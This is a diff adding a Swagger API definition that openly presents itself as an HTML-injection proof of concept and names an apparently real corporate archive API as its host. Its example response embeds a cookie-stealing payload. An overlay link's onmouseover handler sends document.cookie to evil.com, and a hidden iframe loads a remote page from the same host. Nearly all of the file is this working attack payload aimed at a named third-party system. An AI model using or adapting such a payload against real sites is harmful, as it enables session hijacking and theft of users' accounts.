@@ -1,0 +1,29 @@
+{
+  "swagger": "2.0",
+  "info": {
+    "version": "1.0.0",
+    "title": "Advanced HTML Injection PoC",
+    "description": "Proof of Concept for HTML Injection with cookie theft"
+  },
+  "host": "dmsapi.intm.econtracting.mercedes-benz.com",
+  "basePath": "/archiveapi",
+  "schemes": ["https"],
+  "paths": {
+    "/test": {
+      "get": {
+        "summary": "Test endpoint",
+        "description": "Demonstration of advanced HTML Injection payload",
+        "responses": {
+          "200": {
+            "description": "Successful response",
+            "examples": {
+              "application/json": {
+                "message": "<a href=\"#\" style=\"position:absolute;top:10px;left:10px;padding:10px;background:#f00;color:#fff;font-weight:bold;z-index:9999;\" onmouseover=\"fetch('https://evil.com/steal?cookie=' + encodeURIComponent(document.cookie))\">Hover me to steal cookie</a><iframe src=\"https://evil.com/malicious.html\" style=\"display:none\"></iframe>"
+              }
+            }
+          }
+        }
+      }
+    }
+  }
+}
